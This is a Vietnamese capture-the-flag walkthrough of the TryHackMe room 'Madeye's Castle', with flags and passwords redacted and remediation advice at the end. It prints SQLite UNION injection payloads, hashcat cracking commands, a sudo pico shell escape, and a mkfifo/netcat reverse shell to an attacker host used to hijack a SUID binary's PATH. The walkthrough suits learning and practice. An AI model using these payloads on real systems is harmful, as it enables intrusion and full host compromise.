@@ -1,0 +1,155 @@
+---
+title: "Madeye's Castle"
+description: 'Một spell list trên SMB cộng một UNION injection SQLite dump các hash mật khẩu crack bằng wordlist rule theo chủ đề; sudo pico chuyển giữa các user, và một SUID binary trò đoán số seed theo time với lời gọi uname không đường dẫn bị PATH-hijack lên root.'
+date: 2026-02-28
+platform: tryhackme
+room: "Madeye's Castle"
+roomUrl: 'https://tryhackme.com/room/madeyescastle'
+difficulty: medium
+tags:
+  - 'web'
+  - 'sql-injection'
+  - 'smb'
+  - 'password-cracking'
+  - 'sudo'
+  - 'reverse-engineering'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'sql injection'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+  - 'executable path hijacking'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Madeye's Castle" trên TryHackMe — một box chủ đề Harry Potter. Một SMB share đọc được cho một spell wordlist và các gợi ý; một UNION injection SQLite trong form login dump các hash SHA-512 ta crack bằng một wordlist rule theo chủ đề;_ _`sudo pico`_ _chuyển sang user thứ hai; và một SUID binary trò đoán số với RNG seed theo time và một lời gọi_ _`uname`_ _không đường dẫn bị PATH-hijack lên root._
+
+> Madeye's Castle là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Flag dùng định dạng `RME{...}` của phòng và mọi mật khẩu khôi phục được hiển thị dưới dạng `RME{<redacted>}` / `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Một trang Apache mặc định gợi ý vhost `hogwartz-castle.thm`; một **SMB** share NULL-session (`sambashare`) chứa `spellnames.txt` (spell wordlist) và `.notes.txt` gợi ý mật khẩu “won't rock you” (tức spell + rules, không phải rockyou) → form login **dính SQLite injection**; một UNION dump thủ công bảng `users` cho **hash SHA-512** → crack bằng rule `best64` của `hashcat` trên spell list → khôi phục mật khẩu của **harry** → SSH thành harry (user1) → `sudo -u hermonine /usr/bin/pico` thoát qua `pico -s /bin/sh` thành **hermonine** (user2) → SUID `/srv/time-turner/swagger` là trò đoán số mà `rand()` **seed theo time** (đoán được) và gọi **`uname`** **không đường dẫn** → đưa lại con số dự đoán và **PATH-hijack** **`uname`** bằng một reverse shell để lên **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH, Apache, và Samba:
+
+```text
+22/tcp  open  ssh    OpenSSH 8.2p1 Ubuntu
+80/tcp  open  http   Apache 2.4.41   # default page; source comment -> vhost hogwartz-castle.thm
+139/445 open  smb    Samba 4
+```
+
+Thêm `hogwartz-castle.thm` vào `/etc/hosts`. Một phiên SMB NULL lộ `sambashare` (“Harry's Important Files”):
+
+```text
+smbclient //$IP/sambashare -U harry   # (blank password)
+# spellnames.txt  (spell list)   .notes.txt (hints)
+```
+
+`.notes.txt`: _tên spell “will not rock you”_ (tức dùng spell list + rules, không phải rockyou) và _Hermione thích trình soạn thảo cổ_ (pico/nano — ghi nhớ cho sau).
+
+### **Lỗ hổng**
+
+Điểm vào là một **UNION-based SQL injection** kinh điển trên backend **SQLite**, và privesc là một SUID binary có lỗ. Wordlist theo chủ đề là mẹo: các hash chỉ gục trước spell list chạy qua một bộ rule, không phải từ điển chung.
+
+<Callout type="insight">
+
+Hai chi tiết quyết định box này. (1) DB là **SQLite**, nên enumerate bằng `sqlite_version()` và `sqlite_master` thay vì `information_schema` của MySQL. (2) Binary root `swagger` seed RNG từ **time**, nên số “ngẫu nhiên” của nó đoán được — và khi đoán đúng nó chạy `uname` **không đường dẫn tuyệt đối**. Lời gọi không định danh đó là một **PATH hijack** kinh điển: đặt một `uname` độc hại sớm hơn trong `$PATH` và chương trình SUID chạy nó dưới quyền root.
+
+</Callout>
+
+### **Bước 1 — UNION injection SQLite → dump các hash**
+
+Tham số `user` của form login dính injection. Xác nhận SQLite, tìm 4 cột (1 và 4 phản chiếu), rồi dump:
+
+```text
+' union select sqlite_version(),2,3,4-- -
+' union select group_concat(tbl_name),2,3,4 FROM sqlite_master-- -            # users
+' union select sql,2,3,4 FROM sqlite_master WHERE name='users'-- -           # name,password,admin,notes
+' union select group_concat(password),2,3,4 FROM users-- -                   # SHA-512 hashes
+' union select group_concat(notes),2,3,4 FROM users-- -                      # password hints
+```
+
+### **Bước 2 — crack bằng wordlist rule theo chủ đề → SSH thành harry (user1)**
+
+Các gợi ý trỏ tới rules trên spell list. Tạo ứng viên và crack các hash SHA-512:
+
+```text
+hashcat --stdout -r /usr/share/hashcat/rules/best64.rule spellnames.txt > wordlists.txt
+hashcat -m 1700 -a 0 hash_password.txt wordlists.txt
+# <one hash> : <redacted>   (harry's password, a spell + rule mutation)
+ssh harry@$IP
+harry@...:~$ cat user1.txt   # RME{<redacted>}
+```
+
+### **Bước 3 — sudo pico → hermonine (user2)**
+
+```text
+harry@...:~$ sudo -l
+# (hermonine) /usr/bin/pico
+harry@...:~$ sudo -u hermonine /usr/bin/pico -s /bin/sh   # GTFOBins: run a shell from pico
+$ python3 -c 'import pty;pty.spawn("/bin/bash")'
+hermonine@...:~$ cat user2.txt   # RME{<redacted>}
+```
+
+### **Bước 4 — PATH-hijack SUID binary seed theo time → root**
+
+`/srv/time-turner/swagger` là SUID root. Nó yêu cầu đoán một số và, khi sai, in số đó ra. Ghidra cho thấy `rand()` seed từ `time()` (nên lặp lại trong cùng một giây) và một lần đoán đúng gọi `impressive()`, hàm chạy **`uname`** không đường dẫn. Ta lợi dụng cả hai: trả số vừa in thẳng lại (“time-turner”), và đặt một `uname` độc hại đầu tiên trong `$PATH`:
+
+```text
+# malicious uname = reverse shell
+echo 'rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4444 >/tmp/f' > /tmp/uname
+chmod +x /tmp/uname
+export PATH=/tmp:$PATH
+# feed the predicted number back into the same binary in one pipeline:
+echo '111' | ./swagger | grep "of" | cut -f5 -d' ' | ./swagger
+# -> "Nice use of the time-turner!" -> impressive() runs uname (our shell) as root
+```
+
+```text
+# attacker
+nc -lvnp 4444
+# whoami -> root ; cat /root/root.txt -> RME{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một SQL injection chưa xác thực dump toàn bộ hash mật khẩu, mà một lần crack rule theo chủ đề biến thành một login SSH dùng được. Một luật `sudo` quá rộng (`pico`) chuyển user, và một SUID binary với RNG seed theo time đoán được và lời gọi `uname` không định danh cho phép PATH-hijack lên root đầy đủ — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Tham số hoá truy vấn login** và đừng để nó dính UNION injection; lưu mật khẩu bằng hash chậm có salt (argon2/bcrypt), không phải SHA-512 thô.
+- **Không publish wordlist/hint trên một SMB share mở**, và bắt xác thực cho `sambashare`.
+- **Siết sudo.** `pico`/`nano` sinh shell (GTFOBins); không bao giờ cấp một editor qua sudo.
+- **Sửa SUID binary:** seed RNG từ một CSPRNG, và gọi chương trình ngoài bằng đường dẫn tuyệt đối (hoặc tránh hẳn `system`/`exec` các binary phân giải theo PATH) và một môi trường đã làm sạch.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Biết DBMS của bạn.** SQLite injection dùng `sqlite_master`/`sqlite_version()`, không phải `information_schema`.
+- **Wordlist theo chủ đề thắng từ điển chung.** Các hash chỉ crack được với spell + rules.
+- **Editor dưới sudo là shell.** `pico -s /bin/sh` là một pivot tức thì.
+- **Lệnh không định danh + RNG yếu = root.** Một `uname` tương đối trong SUID binary là một PATH-hijack; một `rand()` seed theo time là đoán được.
+
+Madeye's Castle là một chuỗi theo chủ đề gọn gàng, mọi manh mối — spell, editor cũ, time-turner — đều ánh xạ tới một kỹ thuật thật. Cảm ơn đã đọc.
